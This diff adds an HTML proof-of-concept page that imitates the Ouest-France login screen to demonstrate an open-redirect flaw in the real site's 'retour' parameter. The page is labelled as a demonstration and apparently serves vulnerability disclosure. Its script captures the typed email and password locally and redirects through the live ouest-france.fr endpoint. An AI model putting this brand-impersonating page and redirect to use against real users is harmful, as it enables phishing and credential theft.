@@ -1,0 +1,266 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Ouest-France - Connexion</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+            background: #f5f5f5;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .login-container {
+            max-width: 420px;
+            width: 100%;
+            background: white;
+            border-radius: 12px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.1);
+            overflow: hidden;
+        }
+
+        .header {
+            background: #e2001a;
+            padding: 24px;
+            text-align: center;
+        }
+
+        .logo {
+            font-size: 28px;
+            font-weight: bold;
+            color: white;
+            letter-spacing: -0.5px;
+        }
+
+        .logo span {
+            font-weight: normal;
+            font-size: 14px;
+            opacity: 0.9;
+        }
+
+        .content {
+            padding: 32px;
+        }
+
+        .title {
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 8px;
+            color: #1a1a1a;
+        }
+
+        .subtitle {
+            color: #666;
+            font-size: 14px;
+            margin-bottom: 24px;
+        }
+
+        .warning-banner {
+            background: #fff3cd;
+            border-left: 4px solid #ffc107;
+            padding: 12px 16px;
+            margin-bottom: 24px;
+            font-size: 13px;
+            color: #856404;
+            border-radius: 6px;
+        }
+
+        .warning-banner strong {
+            display: block;
+            margin-bottom: 4px;
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            font-size: 14px;
+            font-weight: 500;
+            margin-bottom: 6px;
+            color: #333;
+        }
+
+        input {
+            width: 100%;
+            padding: 12px 14px;
+            font-size: 16px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            transition: border-color 0.2s;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: #e2001a;
+        }
+
+        button {
+            width: 100%;
+            padding: 12px;
+            background: #e2001a;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+
+        button:hover {
+            background: #c00016;
+        }
+
+        .divider {
+            text-align: center;
+            margin: 24px 0;
+            font-size: 13px;
+            color: #999;
+            position: relative;
+        }
+
+        .divider::before,
+        .divider::after {
+            content: '';
+            position: absolute;
+            top: 50%;
+            width: 40%;
+            height: 1px;
+            background: #eee;
+        }
+
+        .divider::before { left: 0; }
+        .divider::after { right: 0; }
+
+        .google-btn {
+            background: white;
+            border: 1px solid #ddd;
+            color: #333;
+            margin-bottom: 16px;
+        }
+
+        .google-btn:hover {
+            background: #f5f5f5;
+        }
+
+        .footer-links {
+            text-align: center;
+            margin-top: 24px;
+            font-size: 13px;
+        }
+
+        .footer-links a {
+            color: #666;
+            text-decoration: none;
+            margin: 0 8px;
+        }
+
+        .footer-links a:hover {
+            color: #e2001a;
+        }
+
+        .demo-note {
+            background: #f0f0f0;
+            padding: 12px;
+            border-radius: 8px;
+            margin-top: 20px;
+            font-size: 12px;
+            text-align: center;
+            color: #555;
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-container">
+    <div class="header">
+        <div class="logo">OUEST-FRANCE <span>• Actualités</span></div>
+    </div>
+
+    <div class="content">
+        <div class="warning-banner">
+            <strong>⚠️ DEMONSTRATION PURPOSES ONLY</strong>
+            This is a simulated phishing page to demonstrate the Open Redirect vulnerability.
+            Real Ouest-France login page looks similar but won't redirect to attacker sites.
+        </div>
+
+        <div class="title">Se connecter</div>
+        <div class="subtitle">Accédez à votre espace personnel</div>
+
+        <form id="loginForm" method="GET" action="https://www.ouest-france.fr/landing-got">
+            <input type="hidden" name="login" value="true">
+            
+            <div class="input-group">
+                <label>Email ou identifiant</label>
+                <input type="text" id="username" placeholder="exemple@email.com" required>
+            </div>
+
+            <div class="input-group">
+                <label>Mot de passe</label>
+                <input type="password" id="password" placeholder="••••••••" required>
+            </div>
+
+            <button type="submit">Se connecter</button>
+        </form>
+
+        <div class="divider">ou</div>
+
+        <button class="google-btn" id="googleBtn">
+            🔑 Continuer avec Google
+        </button>
+
+        <div class="footer-links">
+            <a href="#">Mot de passe oublié ?</a>
+            <a href="#">Créer un compte</a>
+        </div>
+
+        <div class="demo-note">
+            <strong>🔬 DEMO:</strong> After "login" (any email/password works in this demo),<br>
+            you'll be redirected to <code style="background:#e0e0e0;padding:2px 4px;border-radius:4px;">google.com</code><br>
+            → This proves the <strong>Open Redirect vulnerability</strong> exists.
+        </div>
+    </div>
+</div>
+
+<script>
+    const urlParams = new URLSearchParams(window.location.search);
+    const retourUrl = urlParams.get('retour') || 'https://google.com';
+
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        const username = document.getElementById('username').value;
+        const password = document.getElementById('password').value;
+        
+        // Demo: Just store in sessionStorage to simulate "login"
+        sessionStorage.setItem('demo_user', username);
+        sessionStorage.setItem('demo_pass', password);
+        
+        // ALERT: In real attack, credentials would be sent to attacker's server
+        console.log('⚠️ DEMO - Credentials captured:', { username, password });
+        alert(`⚠️ DEMO - Credentials captured:\nEmail: ${username}\nPassword: ${password}\n\nIn a real attack, these would be sent to the attacker.`);
+        
+        // The actual exploit: redirect using the open redirect
+        window.location.href = `https://www.ouest-france.fr/landing-got?login=true&retour=${encodeURIComponent(retourUrl)}`;
+    });
+
+    document.getElementById('googleBtn').addEventListener('click', function() {
+        window.location.href = `https://www.ouest-france.fr/landing-got?login=true&retour=${encodeURIComponent(retourUrl)}`;
+    });
+</script>
+
+</body>
+</html>
